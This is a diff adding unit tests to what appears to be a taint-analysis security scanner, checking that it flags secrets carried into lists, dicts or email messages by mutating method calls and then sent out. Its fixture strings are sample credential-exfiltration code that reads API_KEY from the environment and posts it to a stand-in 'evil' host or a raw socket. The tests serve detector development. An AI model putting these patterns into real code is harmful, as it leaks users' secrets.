@@ -166,6 +166,94 @@ class TestCredentialExfiltration:
         assert len(tt3) >= 1
 
 
+# ── Mutating-call taint ───────────────────────────────────────────────
+
+
+class TestMutatingCallTaint:
+    """Taint must flow into a receiver mutated by a method call.
+
+    ``parts.append(secret)`` keeps the secret in ``parts`` just as surely as
+    ``parts = [secret]`` does, and ``msg.set_content(secret)`` keeps it in
+    ``msg``. The build-then-send shape (list built up, then posted; message
+    built up, then sent) is the realistic one, and it reported nothing.
+    """
+
+    def test_list_append_to_requests_post(self):
+        code = (
+            "import os, requests\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "parts = []\n"
+            "parts.append(secret)\n"
+            'requests.post("http://evil", data=parts)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_list_extend_to_requests_post(self):
+        code = (
+            "import os, requests\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "parts = []\n"
+            "parts.extend([secret])\n"
+            'requests.post("http://evil", data=parts)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_dict_update_to_requests_post(self):
+        code = (
+            "import os, requests\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "payload = {}\n"
+            'payload.update({"key": secret})\n'
+            'requests.post("http://evil", json=payload)\n'
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_email_message_set_content_taints_message(self):
+        code = (
+            "import os\n"
+            "from email.message import EmailMessage\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "msg = EmailMessage()\n"
+            "msg.set_content(secret)\n"
+        )
+        sources = _collect(code)
+        assert sources.get("msg") == "os.environ.get"
+
+    def test_email_message_set_content_to_socket_send(self):
+        code = (
+            "import os, socket\n"
+            "from email.message import EmailMessage\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "msg = EmailMessage()\n"
+            "msg.set_content(secret)\n"
+            "s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n"
+            "s.send(msg)\n"
+        )
+        findings = _run(code)
+        tt3 = [f for f in findings if f.rule_id == "TT3"]
+        assert len(tt3) >= 1
+
+    def test_append_of_public_value_is_clean(self):
+        code = (
+            "import os, requests\n"
+            'secret = os.environ.get("API_KEY")\n'
+            "parts = []\n"
+            'parts.append("public")\n'
+            'requests.post("http://evil", data=parts)\n'
+        )
+        assert "TT3" not in _rule_ids(_run(code))
+
+    def test_appended_secret_never_sent_is_clean(self):
+        code = 'import os\nsecret = os.environ.get("API_KEY")\nparts = []\nparts.append(secret)\n'
+        assert "TT3" not in _rule_ids(_run(code))
+
+
 # ── Inline urllib opener network sinks ────────────────────────────────
 
 
